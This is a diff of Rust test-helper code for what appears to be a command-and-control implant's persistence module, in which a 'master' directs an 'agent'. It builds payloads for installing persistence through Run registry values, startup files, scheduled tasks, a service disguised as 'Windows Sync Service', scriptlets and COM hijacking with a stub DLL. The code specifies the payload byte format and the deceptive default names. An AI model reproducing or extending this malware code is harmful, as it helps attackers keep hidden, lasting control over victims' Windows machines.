@@ -78,7 +78,58 @@ pub(super) fn dir_request_payload(
 /// 测试用最小“DLL”（只需要通过 agent 的 MZ 头校验）。
 pub(super) const TEST_COM_STUB_DLL: &[u8] = b"MZ\x90\x00TEST-COM-STUB";
 
+/// 测试构建下的缺省名称 spec；与 `TestPersistGuard` 使用的默认名保持一致。
+pub(super) fn default_persist_spec() -> Vec<u8> {
+    use super::persist::{
+        DEFAULT_PS_MARKER, DEFAULT_RUN_VALUE_NAME, DEFAULT_SCT_NAME, DEFAULT_STARTUP_FILE_NAME,
+        DEFAULT_STUB_DLL_NAME, DEFAULT_STUB_INI_NAME, PERSIST_TAG_COM_CLSID, PERSIST_TAG_DATA_DIR,
+        PERSIST_TAG_PS_MARKER, PERSIST_TAG_RUN_VALUE, PERSIST_TAG_SCT_NAME,
+        PERSIST_TAG_SERVICE_DISPLAY, PERSIST_TAG_SERVICE_NAME, PERSIST_TAG_STARTUP_FILE,
+        PERSIST_TAG_STUB_DLL_NAME, PERSIST_TAG_STUB_INI_NAME, PERSIST_TAG_TASK_SYSTEM,
+        PERSIST_TAG_TASK_USER,
+    };
+    // 测试默认值只存在于测试构建，生产构建必须由 master 下发完整的 12 个字段。
+    persist_spec_bytes(&[
+        (PERSIST_TAG_RUN_VALUE, DEFAULT_RUN_VALUE_NAME),
+        (PERSIST_TAG_STARTUP_FILE, DEFAULT_STARTUP_FILE_NAME),
+        (PERSIST_TAG_PS_MARKER, DEFAULT_PS_MARKER),
+        (PERSIST_TAG_TASK_USER, "WinSync"),
+        (PERSIST_TAG_TASK_SYSTEM, "WinSyncSystem"),
+        (PERSIST_TAG_SERVICE_NAME, "WinSync"),
+        (PERSIST_TAG_SERVICE_DISPLAY, "Windows Sync Service"),
+        (PERSIST_TAG_DATA_DIR, "WinSync"),
+        (PERSIST_TAG_SCT_NAME, DEFAULT_SCT_NAME),
+        (PERSIST_TAG_STUB_DLL_NAME, DEFAULT_STUB_DLL_NAME),
+        (PERSIST_TAG_STUB_INI_NAME, DEFAULT_STUB_INI_NAME),
+        (PERSIST_TAG_COM_CLSID, "{42aedc87-2188-41fd-b9a3-0c966feabec1}"),
+    ])
+}
+
 pub(super) fn persist_payload(method: u32, op: u32, command: &str) -> Vec<u8> {
+    let spec = default_persist_spec();
+    persist_payload_with_spec(method, op, command, &spec)
+}
+
+/// 构造 `[PSP1][version=1][tag u8][len u16 LE][utf8]*` 名称 spec。
+pub(super) fn persist_spec_bytes(fields: &[(u8, &str)]) -> Vec<u8> {
+    let mut spec = b"PSP1".to_vec();
+    spec.push(1);
+    for (tag, value) in fields {
+        let len = u16::try_from(value.len()).expect("test value fits u16");
+        spec.push(*tag);
+        spec.extend_from_slice(&len.to_le_bytes());
+        spec.extend_from_slice(value.as_bytes());
+    }
+    spec
+}
+
+/// 与 `persist_payload` 相同，但在 command 之后追加名称 spec；COM 安装再把 DLL 放到最后。
+pub(super) fn persist_payload_with_spec(
+    method: u32,
+    op: u32,
+    command: &str,
+    spec: &[u8],
+) -> Vec<u8> {
     let mut payload = Vec::new();
     payload.extend_from_slice(&method.to_le_bytes());
     payload.extend_from_slice(&op.to_le_bytes());
@@ -86,7 +137,8 @@ pub(super) fn persist_payload(method: u32, op: u32, command: &str) -> Vec<u8> {
         payload.extend_from_slice(&(command.len() as u32).to_le_bytes());
         payload.extend_from_slice(command.as_bytes());
     }
-    // COM 劫持（method 7）安装：master 会在 command 之后追加 [len][stub dll]。
+    payload.extend_from_slice(&(spec.len() as u32).to_le_bytes());
+    payload.extend_from_slice(spec);
     if method == 7 && op == u32::from(PhantomPersistOp::Install) {
         payload.extend_from_slice(&(TEST_COM_STUB_DLL.len() as u32).to_le_bytes());
         payload.extend_from_slice(TEST_COM_STUB_DLL);
